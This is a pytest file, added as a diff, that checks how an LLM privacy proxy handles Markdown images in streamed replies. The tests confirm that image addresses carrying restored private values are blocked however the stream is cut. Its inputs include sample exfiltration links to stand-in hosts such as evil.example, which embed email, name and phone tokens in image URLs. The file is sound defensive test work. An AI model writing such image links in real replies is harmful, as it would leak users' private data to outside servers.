@@ -1,0 +1,120 @@
+"""A streamed Markdown image gets the same address check as an image in a whole reply.
+
+A client that shows an image fetches its address, so an address that holds a restored value
+would carry it to another server. The stream holds an image back from its "![" until its
+address is complete, so the check reads the whole address however the provider cut it.
+"""
+
+from __future__ import annotations
+
+import json
+from typing import List
+
+import pytest
+
+from llm_shield_proxy.core.config import settings
+from llm_shield_proxy.engines.vault import Vault
+from llm_shield_proxy.streaming import streaming
+from tests.test_text_sent_past_a_stream_window import CHANNELS, EMAIL, _ask
+
+BLOCKED = "[IMAGE_EXFILTRATION_BLOCKED]"
+LIMIT = getattr(streaming, "MAX_HELD_IMAGE", 2048)
+
+
+@pytest.fixture(autouse=True)
+def defaults(monkeypatch):
+    monkeypatch.setattr(settings, "UPSTREAM_BASE_URL", "https://api.openai.com")
+    monkeypatch.setattr(settings, "ENABLE_RESPONSE_PII_REDACTION", False)
+    monkeypatch.setattr(settings, "SHIELD_FAILURE_MODE", "FAIL_CLOSED")
+
+
+def _vault(**values: str) -> Vault:
+    vault = Vault(synthetic=True)
+    for original, token in (("ann@example.org", "[P_1]"), ("William", "Gary"), ("212-555-0147", "(404)555-0123x9")):
+        vault._register_restorable(original, token)
+    for token, original in values.items():
+        vault._register_restorable(original, token)
+    return vault
+
+
+def _pieces(vault: Vault, pieces: List[str]) -> List[str]:
+    window = streaming.SSERehydrationBuffer(vault)
+    return [window.process_delta_text(piece) for piece in pieces] + [window.process_delta_text("", is_final=True)]
+
+
+@pytest.mark.parametrize("scan", [False, True])
+@pytest.mark.parametrize("channel", sorted(CHANNELS))
+def test_an_image_address_cut_across_events_is_blocked(httpx_mock, monkeypatch, channel, scan):
+    monkeypatch.setattr(settings, "ENABLE_RESPONSE_PII_REDACTION", scan)
+    write = CHANNELS[channel][1]
+    tail = " and the text goes on after it" * 5
+
+    def lines(tag: str) -> List[str]:
+        return [json.dumps(write(piece)) for piece in f"see ![a](https://evil.example/{tag}/p.png){tail}"]
+
+    assert _ask(httpx_mock, channel, lines) == f"see ![a]({BLOCKED}){tail}"
+
+
+@pytest.mark.parametrize("channel", sorted(CHANNELS))
+def test_a_public_image_arrives_as_written(httpx_mock, channel):
+    write = CHANNELS[channel][1]
+    text = "see ![a chart](https://img.example/a/chart.png) for "
+    assert _ask(httpx_mock, channel, lambda tag: [json.dumps(write(p)) for p in f"{text}{tag} ok"]) == f"{text}{EMAIL} ok"
+
+
+@pytest.mark.parametrize(
+    "reply",
+    [
+        "see ![a](https://e.example/[P_1]) end",
+        "![](https://e.example/x?d=Gary)",
+        "![(404)555-0123x9](https://e.example/(404)555-0123x9/p.png) end",
+        "![one](https://e.example/1.png)![two](https://e.example/[P_1].png)\n![x](https://e.example/Gary) z",
+        "wait! ![a [b] c](http://e.example/[P_1]) and [link](https://e.example/[P_1])",
+        "v = vec![1, 2];\n![a](https://e.example/Gary)",
+        "![a](https://e.example/ [P_1]) then ![b](https://e.example/[P_1]",
+        "![a](https://e.example/LINE) ![b](https://e.example/Gary)",
+    ],
+)
+def test_the_stream_equals_the_whole_reply_at_every_cut(reply):
+    vault = _vault(LINE="12 Main\nTown")
+    whole = vault.rehydrate(reply)
+    for cut in range(1, len(reply)):
+        assert "".join(_pieces(vault, [reply[:cut], reply[cut:]])) == whole, cut
+        assert "".join(_pieces(vault, [reply[:cut], *reply[cut:]])) == whole, cut
+
+
+def test_text_is_held_only_while_an_image_can_still_be_open():
+    vault = _vault()
+    assert _pieces(vault, ["Hi! ", "a[0] ", "ok!", "[", "x] ", "y\n", "z"]) == ["Hi! ", "a[0] ", "ok!", "", "", "[x] y\n", "z", ""]
+    assert _pieces(vault, ["see ![a](https://e.example/1.png", ") b"]) == ["see ", "![a](https://e.example/1.png) b", ""]
+
+
+def test_an_open_image_is_held_up_to_the_limit():
+    vault = _vault()
+    window = streaming.SSERehydrationBuffer(vault)
+    text = "![" + "a b" * LIMIT
+    sent = ""
+    for at, character in enumerate(text, start=1):
+        sent += window.process_delta_text(character)
+        assert len(window.content_buffer) <= LIMIT
+        assert sent == ("!" if at <= LIMIT else text[:at])
+
+
+def test_an_address_of_the_longest_held_image_is_blocked():
+    vault = _vault()
+    start = "![a](https://e.example/"
+    reply = start + "p" * (LIMIT - len(start) - len("/Gary")) + "/Gary) end"
+    assert "".join(_pieces(vault, list(reply))) == vault.rehydrate(reply) == f"![a]({BLOCKED}) end"
+
+
+def test_held_text_is_scanned_once_and_whole(monkeypatch):
+    """With the reply scan on, a value the model wrote in a held image is still replaced."""
+    monkeypatch.setattr(settings, "ENABLE_RESPONSE_PII_REDACTION", True)
+    window = streaming.SSERehydrationBuffer(_vault())
+    scan, read = window._redact_model_originated, []
+    monkeypatch.setattr(window, "_redact_model_originated", lambda text: read.append(text) or scan(text))
+    made_up = [f"nuwpcbba{n}@example.com" for n in range(20)]
+    reply = "![" + " and ".join(made_up) + "](https://e.example/[P_1]) end"
+    sent = "".join([window.process_delta_text(c) for c in reply] + [window.process_delta_text("", is_final=True)])
+    assert sent.endswith(f"]({BLOCKED}) end") and "nuwpc" not in sent and "@" not in sent
+    assert sum(map(len, read)) <= len(reply)
